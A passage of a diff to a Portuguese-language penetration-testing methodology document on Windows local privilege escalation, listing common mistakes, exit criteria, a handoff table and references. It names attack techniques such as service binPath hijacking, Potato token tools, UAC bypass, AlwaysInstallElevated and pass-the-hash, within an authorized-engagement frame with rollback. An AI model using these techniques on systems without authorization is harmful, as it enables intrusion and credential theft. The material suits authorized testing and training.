-  habilitado é privesc quase direto — horas perdidas em outro vetor por pular o token.
-- **Confundir admin com SYSTEM, e High com Medium.** Membro de `Administrators` num processo
-  `Medium` ainda não tem o poder: falta elevar (UAC bypass). `whoami /groups` desfaz a confusão.
-- **Confiar cego no winPEAS/PowerUp.** São geradores de candidatos. Todo achado se confirma à mão
-  com `accesschk`/`reg query` antes de gastar um disparo (e de fazer barulho).
-- **Esquecer o espaço em `binPath= `.** `sc config svc binPath= "..."` exige o espaço após o `=`;
-  sem ele o comando falha silenciosamente.
-- **Errar a Potato pela build.** JuicyPotato morre a partir de Server 2019/Win10 1809. Use GodPotato
-  ou PrintSpoofer nas builds modernas; não insista no clássico.
-- **Só uma das chaves de AlwaysInstallElevated.** Precisa de HKLM **e** HKCU em `1`; uma só não
-  eleva.
-- **Kernel exploit cedo demais.** É instável e pode derrubar o alvo. Só depois que todos os vetores
-  de configuração esgotaram, e com a build conferida.
-- **Esquecer de reverter.** Trocou `binPath`, binário de serviço ou script de task? Restaure o
-  original depois — num pentest real a estabilidade do serviço importa.
-- **Não reusar a hash.** Extraiu SAM/LSASS e parou: a hash do admin local costuma abrir outros
-  hosts (pass-the-hash). → `post-exploitation`.
-
----
-
-## 8. Critério de saída
-
-- Um comando retornou `NT AUTHORITY\SYSTEM`, ou um membro de `Administrators` em processo `High`,
-  com `whoami /all` capturado e a precondição do vetor no registro de evidência de
-  `docs/engagement-contract.md`; **ou**
-- o estado "Esgotado" da seção 5 foi atingido, com cada vetor descartado por evidência.
-- Nos dois casos: o que foi alterado ou deixado no host (`binPath`, binário de serviço, script de
-  task, chaves de registro, arquivos de prova, ferramentas enviadas) foi restaurado ou está listado
-  com o rollback.
-- Pare antes disso quando: o host ou um serviço ficar instável; uma condição de parada do contrato
-  for atingida; ou só restar kernel exploit sem permissão para rodá-lo.
-
----
-
-## 9. Próxima skill
-
-| Resultado | Vai para |
-|---|---|
-| SYSTEM ou admin local obtido | `post-exploitation` |
-| Host é de domínio e o próximo passo é de domínio | `active-directory` |
-| Rede ou serviço interno descobertos na enumeração | `pivoting-tunneling` |
-| Build e patches pedem escolha de CVE com fonte atual | `cve-watch` |
-| Esgotado (seção 5) | `progression`; para reabrir a enumeração de credenciais, `post-exploitation` |
-| Caminho registrado, pronto para o relatório | `report-retest` |
-
----
-
-## 10. Referências
-
-- [HackTricks — Windows Local Privilege Escalation](https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation)
-- [PayloadsAllTheThings — Windows Privilege Escalation](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
-- [PEASS-ng (winPEAS)](https://github.com/carlospolop/PEASS-ng)
-- [PowerSploit — PowerUp](https://github.com/PowerShellMafia/PowerSploit) e [GhostPack — SharpUp/Seatbelt](https://github.com/GhostPack)
-- [PrivescCheck — itm4n](https://github.com/itm4n/PrivescCheck)
-- [PrintSpoofer](https://github.com/itm4n/PrintSpoofer), [GodPotato](https://github.com/BeichenDream/GodPotato), [JuicyPotato](https://github.com/ohpe/juicy-potato)
-- [UACME — hfiref0x](https://github.com/hfiref0x/UACME) (bypass de UAC) e [WES-NG](https://github.com/bitsadmin/wesng) (gap de patch/kernel)
-- [FuzzySecurity — Windows Privilege Escalation Fundamentals](https://www.fuzzysecurity.com/tutorials/16.html)
-- [absolomb — Windows Privilege Escalation Guide](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
-- Skills correlatas: `post-exploitation` (SAM/LSASS, pass-the-hash, lateral movement),
-  `progression`, `pivoting-tunneling`, `cve-watch`.
+| Resultado | Vai para | Entrega |
+|---|---|---|
+| SYSTEM ou administrador local obtido | `post-exploitation` | O vetor reproduzível e o que já foi enumerado |
+| Host é de domínio e o próximo passo é de domínio | `active-directory` | Host, conta, sessão |
+| Rede ou serviço interno descobertos | `pivoting-tunneling` | Host, porta ou rede, evidência de escopo |
+| Build e patches pedem escolha de CVE | `cve-watch` | Build, lista de hotfixes |
+| Credencial candidata achada no host | `post-exploitation` | Credencial, origem |
+| Esgotado | `progression` | `log.md` com os vetores descartados |
+| Caminho registrado e alterações fechadas | `report-retest` | `log.md` |
+
+## Recursos
+
+- [enumeracao.md](enumeracao.md) — token, enumeração manual com nativos (com equivalente CIM para o que usava `wmic`), ferramentas automáticas, transferência e remoção. Abra nos passos 2, 5 e 6.
+- [vetores-token.md](vetores-token.md) — prova por privilégio do token e escolha da ferramenta de `SeImpersonate` por build. Abra no passo 3.
+- [vetores-servicos-tarefas.md](vetores-servicos-tarefas.md) — serviços, DLL e PATH, tarefas agendadas e autoruns, cada um com conferência, valor original e restauração. Abra no passo 8.
+- [vetores-instalador-uac-credenciais.md](vetores-instalador-uac-credenciais.md) — AlwaysInstallElevated, UAC e onde ficam credenciais no host. Abra nos passos 4 e 9.
+- [exploits-cve.md](exploits-cve.md) — levantar build e patches, o que conferir antes de um PoC. Abra no passo 10, depois do gate.
+- [ferramentas-e-verificacao.md](ferramentas-e-verificacao.md) — ferramentas e o que foi conferido em qual versão. Abra quando um comando faltar ou recusar uma flag.
+
+## Referências
+
+Consultadas em 2026-11-27.
+
+- [Microsoft — constantes de privilégio](https://learn.microsoft.com/windows/win32/secauthz/privilege-constants)
+- [Microsoft — `sc config`](https://learn.microsoft.com/windows-server/administration/windows-commands/sc-config) e [AlwaysInstallElevated](https://learn.microsoft.com/windows/win32/msi/alwaysinstallelevated)
+- [Microsoft — recursos descontinuados do Windows (WMIC)](https://learn.microsoft.com/windows/whats-new/deprecated-features)
+- [PEASS-ng](https://github.com/peass-ng/PEASS-ng) — winPEAS.
+- [Sysinternals — AccessChk](https://learn.microsoft.com/sysinternals/downloads/accesschk)
+- `docs/engagement-contract.md` — campos do contrato, estados e tabela de alterações.
